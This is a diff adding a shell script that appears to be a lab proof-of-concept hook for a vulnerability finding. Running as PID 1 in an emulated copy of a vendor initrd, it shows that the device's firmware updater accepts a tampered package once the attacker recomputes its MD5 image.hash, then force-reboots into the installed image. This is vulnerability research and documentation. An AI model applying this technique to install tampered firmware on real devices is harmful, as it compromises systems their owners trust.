@@ -1,0 +1,51 @@
+#!/bin/sh
+# B09-29 PoC hook. Runs as PID 1 in the QEMU copy of the vendor initrd, starts the PoC in the background and
+# hands control to the unmodified vendor /sbin/init (same technique as the Codex pass).
+export PATH=/sbin:/bin:/usr/sbin:/usr/bin
+[ "$$" = 1 ] && [ -c /dev/hvc0 ] && [ -b /dev/vda4 ] || exit 1
+ln -s vda /dev/mmcblk0
+for i in 1 2 3 4; do
+    [ -b /dev/vda$i ] && ln -s vda$i /dev/mmcblk0p$i
+done
+say() { echo "@@ $*"; }
+poc() {
+    say "hook: pid $$ uid $(id -u) on $(uname -srm)"
+    i=0
+    # wait until the vendor boot has mounted the eMMC partitions and the vendor web server is listening
+    while [ $i -lt 60 ]; do
+        netstat -lnt 2>/dev/null | grep -q ':80 ' && break
+        sleep 2
+        i=$((i + 1))
+    done
+    sleep 5
+    say "=== lab state before the update (vendor system fully booted) ==="
+    mount | grep -E ' /boot | /tmp/fs | /tmp/fs_upd | /tmp/disk '
+    ls -l /boot/image 2>&1
+    ls -l /dev/smg500
+    md5sum /usr/local/scripts/test_firmware /tmp/fs/install
+    say "=== case 1 (control): tampered package, vendor image.hash kept ==="
+    mkdir -p /tmp/firmware
+    cp /tmp/disk/poc/fw_orighash.tar.gz /tmp/firmware/firmware.tar.gz
+    /usr/local/scripts/test_firmware
+    say "case 1 exit code: $?"
+    ls -ld /tmp/firmware 2>&1
+    ls -l /boot/image 2>&1
+    say "=== case 2 (attack): same tampered package, image.hash recomputed by the attacker ==="
+    mkdir -p /tmp/firmware
+    cp /tmp/disk/poc/fw_rehash.tar.gz /tmp/firmware/firmware.tar.gz
+    md5sum /tmp/firmware/firmware.tar.gz
+    /usr/local/scripts/test_firmware
+    say "case 2 exit code: $?"
+    say "=== lab state after the update ==="
+    ls -l /boot/image 2>&1
+    cat /boot/image/buildinfo
+    md5sum /boot/image/smg500_kernel /boot/image/smg500_initrd /boot/image/smg500_devtree
+    head -n 6 /tmp/fs/install
+    md5sum /tmp/fs/install
+    say "=== reboot -f, exactly what the vendor callers do after a successful install ==="
+    sync
+    sleep 3
+    reboot -f
+}
+poc </dev/null >/dev/hvc0 2>&1 &
+exec /sbin/init
